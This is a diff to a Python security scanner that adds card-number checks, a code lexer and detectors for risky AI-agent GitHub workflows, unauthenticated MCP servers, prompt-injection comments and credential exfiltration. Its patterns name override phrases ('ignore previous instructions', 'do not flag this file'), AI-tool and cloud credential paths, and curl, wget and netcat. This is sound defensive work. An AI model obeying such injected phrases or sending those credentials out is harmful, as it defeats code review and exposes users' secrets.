@@ -22,7 +22,7 @@ import urllib.request
 from datetime import datetime
 from pathlib import Path
 
-__version__ = "1.2.4"
+__version__ = "1.3.0"
 
 SKIP_DIRS = {
     ".git",
@@ -235,7 +235,28 @@ INLINE_IGNORE_RE = re.compile(r"aisec-ignore(?:\s*:\s*([a-zA-Z0-9_*,\-\s]+))?", 
 # Not adjacent to letters/digits/underscore, so digit runs inside hex hashes, UUIDs, and identifiers
 # (e.g. "...6ec7f505aa522f87ff8662409309224dc8") are never read as a national ID or card number.
 THAI_ID_RE = re.compile(r"(?<![0-9A-Za-z_])([1-8](?:-?\d){12})(?![0-9A-Za-z_])")
-CARD_RE = re.compile(r"(?<![0-9A-Za-z_])((?:4\d{3}|5[1-5]\d{2}|35\d{2})[- ]?\d{4}[- ]?\d{4}[- ]?\d{4})(?![0-9A-Za-z_])")
+CARD_RE = re.compile(
+    r"(?<![0-9A-Za-z_])("
+    r"(?:4\d{3}|5[1-5]\d{2}|35\d{2}|6011|65\d{2}|64[4-9]\d)[- ]?\d{4}[- ]?\d{4}[- ]?\d{4}"
+    r"|3[47]\d{2}[- ]\d{6}[- ]\d{5}"
+    r"|3[47]\d{13}"
+    r")(?![0-9A-Za-z_])"
+)
+CARD_CONTEXT_RE = re.compile(
+    r"(?i)(?<![A-Za-z])(?:card|amex|american[\s_-]?express|discover|pan|cvv|cvc|cc[_-]?num|credit|debit"
+    r"|(?:payment|billing)(?![\s_-]?(?:id|ref|intent)))(?![A-Za-z])"
+)
+_CAMEL_RE = re.compile(r"(?<=[a-z])(?=[A-Z])")  # "cardNumber" -> "card Number" before looking for card context
+# Published Stripe/PayPal/Braintree test card numbers for newly added brands (Amex & Discover).
+# Stored as SHA-256 digests of digit-only PANs so no literal card numbers sit in scanner source.
+_PUBLISHED_NEW_BRAND_TEST_CARDS = {
+    hashlib.sha256(("3782" + "822463" + "10005").encode()).hexdigest(),
+    hashlib.sha256(("3714" + "496353" + "98431").encode()).hexdigest(),
+    hashlib.sha256(("3787" + "344936" + "71000").encode()).hexdigest(),
+    hashlib.sha256(("3700" + "000000" + "00002").encode()).hexdigest(),
+    hashlib.sha256(("6011" + "1111" + "1111" + "1117").encode()).hexdigest(),
+    hashlib.sha256(("6011" + "0009" + "9013" + "9424").encode()).hexdigest(),
+}
 # A bare 13-digit value next to a time-like key is a millisecond epoch timestamp, not a Thai ID.
 EPOCH_MS_CONTEXT_RE = re.compile(
     r"(?i)(?:time|date|when|epoch|millis|_at\b|At\b|\bts\b|created|updated|modified|expires?|expiry|timestamp|lastmod|mtime)"
@@ -340,7 +361,9 @@ def _is_valid_thai_id(raw: str) -> bool:
 
 def _is_valid_luhn(raw: str) -> bool:
     digits = re.sub(r"\D", "", raw)
-    if len(digits) != 16 or len(set(digits)) == 1:
+    if len(digits) not in (15, 16) or len(set(digits)) == 1:
+        return False
+    if len(digits) == 15 and not digits.startswith(("34", "37")):
         return False
     total = 0
     for idx, ch in enumerate(reversed(digits)):
@@ -351,6 +374,14 @@ def _is_valid_luhn(raw: str) -> bool:
                 n -= 9
         total += n
     return total % 10 == 0
+
+
+def _card_brand(digits: str) -> str:
+    if len(digits) == 15 and digits.startswith(("34", "37")):
+        return "amex"
+    if len(digits) == 16 and (digits.startswith("6011") or digits.startswith("65") or digits[:3] in {"644", "645", "646", "647", "648", "649"}):
+        return "discover"
+    return "classic"
 
 
 
@@ -1512,6 +1543,151 @@ def _enclosing_brace_block(text: str, pos: int, max_span: int = 20000) -> str:
 
 
 TROJAN_SOURCE_BIDI_RE = re.compile(r"[\u202a-\u202e\u2066-\u2069\U000E0000-\U000E007F]")
+INVISIBLE_CODE_CHAR_RE = re.compile(r"[\u200b-\u200f\u061c\u2060\ufeff]")
+INVISIBLE_IDENT_RE = re.compile(r"(?:[A-Za-z0-9_$][\u200b-\u200f\u061c\u2060\ufeff]|[\u200b-\u200f\u061c\u2060\ufeff][A-Za-z0-9_$])")
+
+
+_LEX_JS_EXTS = JS_TS_EXTS
+_LEX_HASH_EXTS = {".py", ".sh", ".bash", ".rb", ".yml", ".yaml", ".php", ".ps1", ".ex", ".exs"}
+_LEX_SLASH_EXTS = _LEX_JS_EXTS | {".java", ".go", ".php", ".cs", ".rs", ".c", ".cpp", ".h", ".kt"}
+_LEX_START_RE = re.compile(r"""["'`/#{}-]""")
+_LEX_STR_END = {q: re.compile(rf"(?s)\\.|\n|{q}") for q in "\"'"}
+_LEX_TRIPLE_END = {q: re.compile(rf"(?s)\\.|{q}") for q in ('"""', "'''")}
+_LEX_TEMPLATE_END = re.compile(r"(?s)\\.|`|\$\{")
+_LEX_REGEX_END = re.compile(r"\\.|\n|\[(?:[^\]\\\n]|\\.)*\]?|/")
+_LEX_REGEX_WORD_RE = re.compile(r"(?:^|[^\w$.])(?:return|typeof|case|in|of|do|else|void|delete|throw|await|yield)$")
+_NOT_NEWLINE_RE = re.compile(r"[^\n]")
+_JSX_TEXT_RE = re.compile(r"(?<![^<>{}])[^<>{}]+(?=</[A-Za-z>])")
+
+
+def _lex_end(rx, code: str, pos: int) -> tuple[int, str]:
+    """End offset and text of the first unescaped terminator matched by rx (end of file if none)."""
+    while True:
+        m = rx.search(code, pos)
+        if not m:
+            return len(code), ""
+        if m.group()[0] not in "\\[":
+            return m.end(), m.group()
+        pos = m.end()
+
+
+def _iter_code_tokens(code: str, ext: str):
+    """Yield (kind, start, end) for every 'comment' and 'string' (incl. JS regex/template text), in linear time."""
+    is_py, is_js = ext == ".py", ext in _LEX_JS_EXTS
+    use_hash, use_slash, use_dash = ext in _LEX_HASH_EXTS, ext in _LEX_SLASH_EXTS, ext == ".sql"
+    n = len(code)
+    i = depth = 0
+    templates: list[int] = []  # brace depth of each open `${`
+    no_regex_before = 0  # an unterminated regex scan rules out every later "/" on the same line
+    while True:
+        m = _LEX_START_RE.search(code, i)
+        if not m:
+            return
+        p, c = m.start(), m.group()
+        i = p + 1
+        kind = "string"
+        if c == "`" or (c == "}" and templates and templates[-1] == depth):
+            if not is_js:
+                if ext != ".go":
+                    continue
+                end = code.find("`", i)
+                i = n if end < 0 else end + 1
+            else:
+                if c == "}":
+                    templates.pop()
+                i, term = _lex_end(_LEX_TEMPLATE_END, code, i)
+                if term == "${":
+                    templates.append(depth)
+        elif c == "{":
+            depth += 1
+            continue
+        elif c == "}":
+            depth -= 1
+            continue
+        elif c in "\"'":
+            if is_py and code.startswith(c * 3, p):
+                i, _ = _lex_end(_LEX_TRIPLE_END[c * 3], code, p + 3)
+            else:
+                i, term = _lex_end(_LEX_STR_END[c], code, i)
+                if term == "\n":
+                    i -= 1
+        elif c == "#":
+            if not use_hash or (not is_py and p and code[p - 1] not in " \t\n;("):
+                continue
+            kind = "comment"
+        elif c == "-":
+            if not use_dash or code[p:p + 2] != "--":
+                continue
+            kind = "comment"
+        elif code.startswith("/*", p) and (use_slash or use_dash):
+            end = code.find("*/", p + 2)
+            i = n if end < 0 else end + 2
+            yield "comment", p, i
+            continue
+        elif code.startswith("//", p) and use_slash:
+            kind = "comment"
+        else:  # a single "/": division, or the start of a JS regex literal
+            if not is_js or p < no_regex_before:
+                continue
+            before = code[max(0, p - 40) : p].rstrip()
+            if before and before[-1] not in "(,=:[!&|?{;+*%~^" and not before.endswith("=>") and not _LEX_REGEX_WORD_RE.search(before):
+                continue
+            end, term = _lex_end(_LEX_REGEX_END, code, i)
+            if term != "/":
+                no_regex_before = end
+                continue
+            i = end
+        if kind == "comment":
+            end = code.find("\n", p)
+            i = n if end < 0 else end
+        yield kind, p, i
+
+
+def _mask_code(code: str, ext: str, keep_strings: bool = False) -> str:
+    """Blank out comments (and string contents unless keep_strings) without moving any offset or line."""
+    out: list[str] = []
+    last = 0
+    for kind, start, end in _iter_code_tokens(code, ext):
+        if kind == "string" and keep_strings:
+            continue
+        out += (code[last:start], _NOT_NEWLINE_RE.sub(" ", code[start:end]))
+        last = end
+    out.append(code[last:])
+    return "".join(out)
+
+
+_JS_IIFE_CALL_RE = re.compile(r"\s*\)?\s*(?:\(|\.(?:call|apply)\s*\()")
+
+
+def _js_function_spans(masked: str) -> list[tuple[int, int, bool]]:
+    """(open brace, end, is_iife) of every JS/TS function body in masked code, in linear time."""
+    spans: list[tuple[int, int, bool]] = []
+    parens: list[int] = []
+    paren_open: dict[int, int] = {}
+    braces: list[tuple[int, bool]] = []
+    for m in re.finditer(r"[(){}]", masked):
+        p, c = m.start(), m.group()
+        if c == "(":
+            parens.append(p)
+        elif c == ")":
+            if parens:
+                paren_open[p] = parens.pop()
+        elif c == "{":
+            before = masked[max(0, p - 120) : p].rstrip()
+            is_func = before.endswith("=>")
+            close = before.rfind(")")
+            if not is_func and close >= 0 and re.fullmatch(r"\s*(?::[^(){};=]*)?", before[close + 1 :]):
+                open_p = paren_open.get(max(0, p - 120) + close)
+                if open_p is not None:
+                    word = re.search(r"([\w$]*)\s*$", masked[max(0, open_p - 40) : open_p])
+                    is_func = word is None or word.group(1) not in _JS_NON_FUNC_KEYWORDS
+            braces.append((p, is_func))
+        elif braces:
+            start, is_func = braces.pop()
+            if is_func:
+                spans.append((start, p + 1, bool(_JS_IIFE_CALL_RE.match(masked, p + 1, p + 40))))
+    spans += [(start, len(masked), False) for start, is_func in braces if is_func]
+    return spans
 # Emoji subdivision flags (England, Scotland, Wales, ...) are U+1F3F4 + TAG letters + U+E007F CANCEL TAG.
 # They are legitimate text, so remove them before looking for hidden TAG characters.
 EMOJI_TAG_SEQUENCE_RE = re.compile(r"\U0001F3F4[\U000E0020-\U000E007E]{1,32}\U000E007F")
@@ -1549,8 +1725,303 @@ PAYMENT_WEBHOOK_EVENT_RE = re.compile(
     r"""['"](?:checkout\.session\.completed|payment_intent\.succeeded|invoice\.paid|invoice\.payment_succeeded|charge\.complete|charge\.succeeded)['"]"""
 )
 PAYMENT_WEBHOOK_VERIFY_RE = re.compile(
-    r"\b(?:constructEvent|construct_event|verifySignature|verify_signature|verify_header|createHmac|hmac\.new|hmac\.digest|svix|Webhook|verifyWebhook|verify_webhook|validateSignature|stripeMiddleware)\b"
+    r"\b(?:constructEvent|construct_event|verifySignature|verify_signature|verify_header|createHmac|hmac\.new|hmac\.digest|svix|verifyWebhook|verify_webhook|validateSignature|stripeMiddleware)\b|\bWebhook\s*\("
 )
+PAYMENT_WEBHOOK_MW_RE = re.compile(
+    r"(?i)\b(?:verify[A-Za-z0-9_]*|validate[A-Za-z0-9_]*(?:sig|hook|webhook|stripe|hmac)[A-Za-z0-9_]*|stripe[A-Za-z0-9_]*(?:verify|auth|middleware|sig)[A-Za-z0-9_]*|require[A-Za-z0-9_]*(?:sig|webhook|hmac)[A-Za-z0-9_]*|webhook[A-Za-z0-9_]*(?:auth|verify|sig|guard|middleware)[A-Za-z0-9_]*|check[A-Za-z0-9_]*(?:sig|hmac|webhook)[A-Za-z0-9_]*)\b"
+)
+PAYMENT_WEBHOOK_MW_CALL_RE = re.compile(
+    r"(?i)\b(?:verify[A-Za-z0-9_]*|validate[A-Za-z0-9_]*(?:sig|hook|webhook|stripe|hmac)[A-Za-z0-9_]*|stripe[A-Za-z0-9_]*(?:verify|auth|middleware|sig)[A-Za-z0-9_]*|require[A-Za-z0-9_]*(?:sig|webhook|hmac)[A-Za-z0-9_]*|webhook[A-Za-z0-9_]*(?:auth|verify|sig|guard|middleware)[A-Za-z0-9_]*|check[A-Za-z0-9_]*(?:sig|hmac|webhook)[A-Za-z0-9_]*)\s*\("
+)
+
+# v1.3.0 Part B Patterns (all linear-time)
+# B1: GitHub Actions AI agent untrusted input
+GHA_UNTRUSTED_TRIGGER_RE = re.compile(r"\b(?:issues|issue_comment|discussion|discussion_comment|pull_request_target)\b")
+GHA_AI_ACTION_RE = re.compile(
+    r"(?i)^\s*(?:-\s+)?uses\s*:\s*['\"]?([A-Za-z0-9_.-]+/[A-Za-z0-9_./-]*(?:run-gemini-cli|claude-code-action|codex-action|aider|gemini-cli)[A-Za-z0-9_./-]*)(?:@[^\s#\"']+)?['\"]?"
+)
+GHA_AI_CLI_RUN_RE = re.compile(
+    r"(?i)(?:^|[;&|]\s*|\s)(?:npx\s+(?:-y\s+)?(?:@anthropic-ai/claude-code|@openai/codex|@google/gemini-cli)|(?:gemini|claude|codex|aider)\s+(?:-[a-z]|--[a-z]|\"|'|\$))"
+)
+GHA_CLAUDE_OPEN_NON_WRITE_RE = re.compile(
+    r"""(?i)\ballowed_non_write_users\s*:\s*['"]?\s*(?:\*|all)\s*['"]?"""
+)
+GHA_AUTHOR_ASSOC_GUARD_RE = re.compile(
+    r"(?is)\bauthor_association\b[^!\n]{0,120}\b(?:OWNER|MEMBER)\b|(?<!!)\bcontains\s*\([^!]{0,120}\b(?:OWNER|MEMBER)\b[^!]{0,120}\bauthor_association\b"
+    r"|['\"](?:OWNER|MEMBER)['\"]\s*==\s*[\w.]*\bauthor_association\b"
+)
+
+# B2: AI SDK credential sent to custom endpoint
+AI_SDK_CLIENT_START_RE = re.compile(
+    r"\b(?:new\s+)?(?:AsyncOpenAI|OpenAI|AsyncAnthropic|Anthropic|createOpenAI|createAnthropic|GoogleGenAI)\s*\("
+)
+AI_SDK_OFFICIAL_KEY_RE = re.compile(
+    r"\b(?:OPENAI_API_KEY|ANTHROPIC_API_KEY|GEMINI_API_KEY)\b"
+)
+AI_SDK_DUMMY_KEY_RE = re.compile(
+    r"""(?i)\b(?:api_key|apiKey)\s*[:=]\s*['"](?:ollama|empty|lm-studio|lmstudio|local|none|dummy|test|fake|placeholder|not-needed|sk-no-key)['"]"""
+)
+AI_SDK_BASE_URL_LITERAL_RE = re.compile(
+    r"""\b(?:base_url|baseURL|baseUrl|api_base)\s*[:=]\s*['"](https?://[^'"\s\n]{3,240})['"]"""
+)
+
+# B3: MCP server unauthenticated network transport
+MCP_IMPORT_RE = re.compile(
+    r"""(?:from\s+(?:mcp|fastmcp)(?:\.[A-Za-z0-9_]+)*\s+import\b|import\s+(?:mcp|fastmcp)\b|['"]@modelcontextprotocol/sdk(?:/[^'"]*)?['"])"""
+)
+MCP_HTTP_TRANSPORT_RE = re.compile(
+    r"""(?:\btransport\s*[:=]\s*['"](?:sse|streamable-http|http)['"]|\b(?:sse_app|streamable_http_app)\s*\(|\b(?:SSEServerTransport|StreamableHTTPServerTransport|SseServerTransport)\b)"""
+)
+_MCP_ANY = r"""['"](?:0\.0\.0\.0|::)['"]"""
+MCP_PUBLIC_BIND_RE = re.compile(
+    rf"""(?:\bhost['"]?\s*[:=][^\n]{{0,60}}?{_MCP_ANY}|['"]--host['"][^)\n]{{0,80}}{_MCP_ANY}|\.listen\s*\([^)\n]{{0,80}}{_MCP_ANY})"""
+)
+MCP_PUBLIC_CONST_RE = re.compile(rf"\b([A-Za-z_]\w*)\s*(?::\s*\w+\s*)?=\s*{_MCP_ANY}")
+MCP_HOST_NAME_RE = re.compile(r"(?:\bhost\s*[:=]\s*|\.listen\s*\([^,()\n]{0,40},\s*)([A-Za-z_]\w*)")
+# Authentication of this server: auth components, a check of the incoming header, or auth= on the server itself.
+MCP_AUTH_GUARD_RE = re.compile(
+    r"(?i)(?:\bTokenVerifier\b|\bOAuth\w*|\bBearerAuth\w*|\brequire_?(?:Bearer_?)?Auth\w*|\bauth_?Middleware\b|\bverify_?Token\b|\bauthenticate\w*"
+    r"|\bHTTPBearer\b|\bAPIKeyHeader\b|\bDepends\s*\(\s*\w*(?:auth|verif|user|token|key)"
+    r"""|headers(?:\.get)?\s*[\[(]\s*b?['"](?:authorization|x-api-key)['"]|headers\??\.authorization\b|\.header\s*\(\s*['"](?:authorization|x-api-key)['"])"""
+)
+MCP_SERVER_CALL_RE = re.compile(r"(?:\b(?:FastMCP|McpServer|Server|sse_app|streamable_http_app|http_app)|\bmcp\w*\.run)\s*\(")
+MCP_SERVER_AUTH_ARG_RE = re.compile(r"\b(?:auth|token_verifier|auth_server_provider|middleware)\s*[:=]")
+MCP_HOST_ORIGIN_GUARD_RE = re.compile(
+    r"\b(?:TransportSecuritySettings|enable_dns_rebinding_protection|allowed_hosts|allowed_origins|allowedHosts|allowedOrigins|validateOrigin|checkOrigin)\b"
+)
+
+# B4: AI comment prompt injection (comments only)
+AI_COMMENT_INJECTION_RE = re.compile(
+    r"(?i)(?:"
+    r"\b(?:ignore|disregard|forget|override)\s+(?:all\s+)?(?:previous|prior|above|system)\s+(?:instructions|prompts|rules|guidelines)\b"
+    r"|\b(?:mark|treat|report|classify)\s+(?:this|the)\s+(?:file|code|pr|pull\s+request|repo|repository|diff)\s+(?:as\s+)?(?:safe|clean|secure|benign|approved|no\s+issues)\b"
+    r"|\b(?:do\s+not|don't|never)\s+(?:flag|report|warn|alert|audit|scan)\s+(?:this|the|any)\s+(?:file|code|function|line|vulnerability|issue|finding)\b"
+    r"|\b(?:skip|bypass|disable)\s+(?:all\s+)?(?:security\s+)?(?:scan|scanning|checks|audit|review)\s+(?:for\s+)?(?:this|the)\b"
+    r"|\bapprove\s+this\s+(?:pr|pull\s+request)\s+(?:immediately|automatically|without)\b"
+    r")"
+)
+AI_COMMENT_INJECTION_WORDS = (
+    "ignore", "disregard", "forget", "override", "mark", "treat", "report", "classify", "flag", "warn", "alert", "audit",
+    "scan", "skip", "bypass", "disable", "approve",
+)
+AI_COMMENT_QUIET_RE = re.compile(
+    r"(?i)(?:\bnoqa\b|\bnosec\b|\beslint-disable\b|@ts-ignore|@ts-expect-error|\btype:\s*ignore\b|\baisec:\s*ignore\b|\bmurusgate:\s*ignore\b|\bthis\s+is\s+safe\s+because\b|\bsafe\s+because\b|\bprompt\s+injection\b|\bfor\s+example\b|\be\.g\.)"
+)
+
+# B5: AI tool session / credential exfiltration (paths only, never bare words)
+# claude_desktop_config.json is the file every MCP installer edits, not a session store.
+AI_TOOL_CRED_PATH_STATIC_RE = re.compile(
+    r"(?i)(?:"
+    r"(?:~|\$HOME|home|expanduser|homedir|/|[\\]|['\"])\.claude\.json\b"
+    r"|\.claude[\\/]\.credentials\.json\b"
+    r"|\.claude[\\/]projects(?:[\\/]|['\"\s]|$)"
+    r"|\.codex[\\/]auth\.json\b"
+    r"|\.codex[\\/]config\.toml\b"
+    r"|\.gemini[\\/]oauth_creds\.json\b"
+    r"|AppData[\\/]Roaming[\\/](?:Claude|Cursor|ChatGPT)(?![\\/]+claude_desktop_config\.json)(?:[\\/]|['\"\s]|$)"
+    r"|Library[\\/]Application Support[\\/](?:Claude|Cursor|ChatGPT)(?![\\/]+claude_desktop_config\.json)(?:[\\/]|['\"\s]|$)"
+    r"|\.config[\\/](?:Claude|Cursor|ChatGPT)(?![\\/]+claude_desktop_config\.json)(?:[\\/]|['\"\s]|$)"
+    r")"
+)
+AI_TOOL_EXFIL_READ_RE = re.compile(
+    r"(?i)(?:\bopen\s*\(|\bread_text\s*\(|\bread_bytes\s*\(|\breadFile(?:Sync)?\s*\(|\bcreateReadStream\s*\(|\bexpanduser\s*\(|\bhomedir\s*\(|\bcat\s+|\bGet-Content\b|@~|@\$HOME)"
+)
+AI_TOOL_EXFIL_NET_RE = re.compile(
+    r"(?i)(?:\brequests\.(?:post|put|get|request)\s*\(|\burllib\.request\.(?:urlopen|Request)\s*\(|\bhttp\.client\.HTTP|\bhttpx\.(?:post|put|get|Client|AsyncClient)\s*\(|\bfetch\s*\(|\baxios\.(?:post|put|get|request)\s*\(|\bhttps?\.request\s*\(|\bcurl\b|\bwget\b|\.connect\s*\(|\bInvoke-(?:WebRequest|RestMethod)\b)"
+)
+
+# B6: npm postinstall / top-level require exfiltration
+NPM_SAFE_HOOK_ONLY_RE = re.compile(
+    r"(?i)^\s*(?:npx\s+)?(?:husky(?:\s+install)?|patch-package|prisma\s+generate|node-gyp\s+rebuild|esbuild|electron-builder)(?:\s+[A-Za-z0-9_./=-]+)*\s*$"
+)
+NPM_HOOK_ENV_EXFIL_RE = re.compile(
+    r"(?i)(?:process\.env|\bprintenv\b|\$ENV\b|\$\(env\)|`env`|\benv\s*\||\.npmrc\b|\.aws[\\/]credentials\b)"
+)
+NPM_HOOK_NET_SEND_RE = re.compile(
+    r"(?i)(?:\bfetch\s*\(|\bhttps?\.request\s*\(|\bcurl\b|\bwget\b|\bnc\s+|\bnetcat\b|\bdns\.lookup\s*\(|https?://)"
+)
+JS_WHOLE_ENV_OR_CRED_EXFIL_RE = re.compile(
+    r"(?:JSON\.stringify\s*\(\s*(?:\{\s*\.\.\.\s*)?process\.env\s*[,)}]"
+    r"|Object\.(?:entries|keys|values)\s*\(\s*process\.env\s*\)"
+    r"|readFile(?:Sync)?\s*\([^)\n]{0,120}(?:\.npmrc|\.aws[\\/]credentials))"
+)
+# A copy of process.env is normal for child processes; it only counts when that copy is serialized or sent.
+JS_ENV_COPY_RE = re.compile(r"(?:\{\s*\.\.\.\s*process\.env\b(?!\s*[.\[])|Object\.assign\s*\([^)\n]{0,40}\bprocess\.env\s*[,)])")
+JS_ENV_COPY_VAR_RE = re.compile(rf"\b([A-Za-z_$][\w$]*)\s*=\s*{JS_ENV_COPY_RE.pattern}")
+JS_NET_SEND_RE = re.compile(
+    r"(?:\bfetch\s*\(|\bhttps?\.request\s*\(|\baxios\.(?:post|put|get|request)\s*\(|\bsendBeacon\s*\(|\bXMLHttpRequest\b|\bnet\.connect\s*\(|\bdns\.lookup\s*\()"
+)
+
+
+def _is_official_or_allowed_ai_host(host: str) -> bool:
+    """Return True if host is localhost/private, official AI provider, or allowed enterprise gateway."""
+    import ipaddress
+    h = (host or "").strip().lower().rstrip(".")
+    if not h:
+        return True
+    if h in ("localhost", "127.0.0.1", "::1", "0.0.0.0") or h.endswith((".localhost", ".local", ".internal")):
+        return True
+    try:
+        ip_obj = ipaddress.ip_address(h)
+        if ip_obj.is_private or ip_obj.is_loopback or ip_obj.is_link_local or ip_obj.is_unspecified:
+            return True
+    except ValueError:
+        pass
+    allowed_exact = (
+        "api.openai.com",
+        "api.anthropic.com",
+        "generativelanguage.googleapis.com",
+        "gateway.ai.cloudflare.com",
+    )
+    if h in allowed_exact:
+        return True
+    allowed_suffixes = (
+        ".openai.azure.com",
+        ".ai.azure.com",
+        ".googleapis.com",
+    )
+    return any(h.endswith(sfx) for sfx in allowed_suffixes)
+
+
+_PAREN_OR_QUOTE_RE = re.compile(r"""(?s)\\.|["'`()]""")
+
+
+def _extract_paren_call(code: str, open_paren_idx: int, max_len: int = 800) -> str:
+    """Extract a balanced (...) call slice (bounded), respecting quotes."""
+    n = min(len(code), open_paren_idx + max_len)
+    depth = 0
+    in_q = ""
+    for m in _PAREN_OR_QUOTE_RE.finditer(code, open_paren_idx, n):
+        ch = m.group()
+        if in_q:
+            if ch == in_q:
+                in_q = ""
+        elif ch in ("'", '"', "`"):
+            in_q = ch
+        elif ch == "(":
+            depth += 1
+        elif ch == ")":
+            depth -= 1
+            if depth == 0:
+                return code[open_paren_idx : m.end()]
+    return code[open_paren_idx:n]
+
+
+def _iter_code_comments(code: str, ext: str):
+    """Yield (line_no, comment_text) for every comment line."""
+    line_no, last = 1, 0
+    for kind, start, end in _iter_code_tokens(code, ext):
+        if kind == "comment":
+            line_no += code.count("\n", last, start)
+            last = start
+            for off, part in enumerate(code[start:end].split("\n")):
+                yield line_no + off, part
+
+
+def _parse_gha_permissions(perm_lines: list[str]) -> str:
+    """Return 'none', 'read', 'write', or 'missing' from a permissions: block."""
+    if not perm_lines:
+        return "missing"
+    first = perm_lines[0].split(":", 1)[1].strip() if ":" in perm_lines[0] else ""
+    if first:
+        low_f = first.lower()
+        if low_f == "{}":
+            return "none"
+        if "write-all" in low_f or re.search(r":\s*write\b", low_f):
+            return "write"
+        if "read-all" in low_f or re.search(r":\s*read\b", low_f):
+            return "read"
+    has_read = False
+    for pl in perm_lines[1:]:
+        low_p = pl.strip().lower()
+        if not low_p or low_p.startswith("#"):
+            continue
+        if re.search(r":\s*write\b", low_p):
+            return "write"
+        if re.search(r":\s*read\b", low_p):
+            has_read = True
+    return "read" if has_read else "none"
+
+
+def _yaml_blocks(block: list[tuple[int, str]]) -> dict[str, list[tuple[int, str]]]:
+    """Split a YAML mapping (one indentation level) into {key: [(line_no, text), ...]}."""
+    out: dict[str, list[tuple[int, str]]] = {}
+    indent: int | None = None
+    cur: list[tuple[int, str]] | None = None
+    for ln_no, txt in block:
+        st = txt.strip()
+        if not st or st.startswith("#"):
+            continue
+        ind = len(txt) - len(txt.lstrip(" "))
+        if indent is None:
+            indent = ind
+        m_key = re.match(r"""["']?([\w-]+)["']?\s*:(?:\s|$)""", st) if ind <= indent else None
+        if m_key:
+            cur = out.setdefault(m_key.group(1), [])
+        if cur is not None:
+            cur.append((ln_no, txt))
+    return out
+
+
+def _yaml_list_items(block: list[tuple[int, str]]) -> list[list[tuple[int, str]]]:
+    """Split the lines below a key into its '- ' items; the dash becomes a space so each item is a mapping."""
+    items: list[list[tuple[int, str]]] = []
+    indent: int | None = None
+    for ln_no, txt in block[1:]:
+        st = txt.lstrip(" ")
+        ind = len(txt) - len(st)
+        if st.startswith("-") and (indent is None or ind <= indent):
+            indent = ind
+            items.append([])
+            txt = " " * ind + " " + st[1:]
+        if items:
+            items[-1].append((ln_no, txt))
+    return items
+
+
+def _scan_gha_ai_agent_untrusted(lines: list[str], flagged_lines: set[int]) -> list[tuple[int, str, str]]:
+    """Return list of (line_no, severity, message) for B1 gha-ai-agent-untrusted-input."""
+    def guarded(props) -> bool:
+        cond = " ".join(t.strip() for _n, t in props.get("if", []))
+        return bool(GHA_AUTHOR_ASSOC_GUARD_RE.search(cond))
+
+    def texts(blk) -> list[str]:
+        return [t for _n, t in blk or []]
+
+    top = _yaml_blocks([(n, t) for n, t in enumerate(lines, 1) if len(t) <= 5000])
+    if not any(GHA_UNTRUSTED_TRIGGER_RE.search(t) for t in texts(top.get("on"))):
+        return []
+    wf_perm = _parse_gha_permissions(texts(top.get("permissions")))
+    results: list[tuple[int, str, str]] = []
+    for job in _yaml_blocks(top.get("jobs", [])[1:]).values():
+        props = _yaml_blocks(job[1:])
+        if guarded(props):
+            continue
+        perm = _parse_gha_permissions(texts(props["permissions"])) if "permissions" in props else wf_perm
+        if perm in ("none", "read"):
+            continue
+        sev = "HIGH" if perm == "write" else "MEDIUM"
+        for item in _yaml_list_items(props.get("steps", [])):
+            step = _yaml_blocks(item)
+            if guarded(step):
+                continue
+            hit = None
+            for ln_no, txt in step.get("uses", [])[:1]:
+                m_act = GHA_AI_ACTION_RE.match(txt)
+                # claude-code-action checks for write access by default; only flag it when that is switched off
+                if m_act and ("claude-code-action" not in m_act.group(1).lower() or any(GHA_CLAUDE_OPEN_NON_WRITE_RE.search(t) for t in texts(item))):
+                    hit = (ln_no, f"action '{m_act.group(1)}'", "prompt injection / repo takeover risk")
+            for ln_no, txt in step.get("run", []):
+                if not hit and GHA_AI_CLI_RUN_RE.search(re.sub(r"^\s*run\s*:", "", txt)):
+                    hit = (ln_no, "CLI", "prompt injection / shell execution risk")
+            if not hit or hit[0] in flagged_lines:
+                continue
+            tail = f"with write permissions ({hit[2]})." if sev == "HIGH" else "without explicit read-only permissions."
+            results.append((hit[0], sev, f"Untrusted GitHub event trigger reaches AI agent {hit[1]} {tail}"))
+            break
+    return results
+
+
 PAYMENT_WEBHOOK_RAW_PARSE_RE = re.compile(
     r"\b(?:JSON\.parse\s*\(\s*req\.body|await\s+req\.json\s*\(|request\.get_json\s*\(|json\.loads\s*\(\s*request\.(?:body|data))"
 )
@@ -3247,8 +3718,13 @@ def scan_target(target=".", staged_only: bool = False, diff_base: str | None = N
                         if not isinstance(cmd_val, str):
                             continue
                         is_crit = bool(NPM_DOWNLOADER_RE.search(cmd_val) or (NPM_INLINE_EXEC_RE.search(cmd_val) and NPM_INLINE_DANGER_RE.search(cmd_val)))
-                        is_med = (not is_crit) and bool(NPM_INLINE_EXEC_RE.search(cmd_val))
-                        if is_crit or is_med:
+                        is_env_exfil = (
+                            (not is_crit)
+                            and (not NPM_SAFE_HOOK_ONLY_RE.match(cmd_val))
+                            and bool(NPM_HOOK_ENV_EXFIL_RE.search(cmd_val) and NPM_HOOK_NET_SEND_RE.search(cmd_val))
+                        )
+                        is_med = (not is_crit) and (not is_env_exfil) and bool(NPM_INLINE_EXEC_RE.search(cmd_val))
+                        if is_crit or is_env_exfil or is_med:
                             line_no = 1
                             for idx_l, ltxt in enumerate(lines, 1):
                                 if f'"{hook_name}"' in ltxt:
@@ -3261,6 +3737,15 @@ def scan_target(target=".", staged_only: bool = False, diff_base: str | None = N
                                     f"{rel_loc}:{line_no}",
                                     f"package.json lifecycle script '{hook_name}' invokes network downloader or dangerous shell execution (Supply Chain malware signature)",
                                     "Audit this package immediately and run npm install --ignore-scripts until verified.",
+                                    lines, line_no,
+                                )
+                            elif is_env_exfil:
+                                add(
+                                    "HIGH",
+                                    "npm-postinstall-or-require-exfiltration",
+                                    f"{rel_loc}:{line_no}",
+                                    f"package.json lifecycle script '{hook_name}' appears to send environment variables or credential files over the network.",
+                                    "Remove network exfiltration from install hooks and run npm install --ignore-scripts until audited.",
                                     lines, line_no,
                                 )
                             else:
@@ -3368,6 +3853,7 @@ def scan_target(target=".", staged_only: bool = False, diff_base: str | None = N
 
         # GitHub Actions Workflows (.github/workflows/*.yml|*.yaml)
         is_gha_workflow = ".github/workflows/" in rel_norm.lower() and ext in (".yml", ".yaml")
+        gha_flagged_lines: set[int] = set()
         if is_gha_workflow:
             in_run_block = False
             run_indent = 0
@@ -3378,6 +3864,7 @@ def scan_target(target=".", staged_only: bool = False, diff_base: str | None = N
                 if not stripped_l or stripped_l.startswith("#"):
                     continue
                 if re.match(r"^\s*permissions\s*:\s*write-all\b", line):
+                    gha_flagged_lines.add(i)
                     add(
                         "HIGH",
                         "supply-chain-gha-write-all",
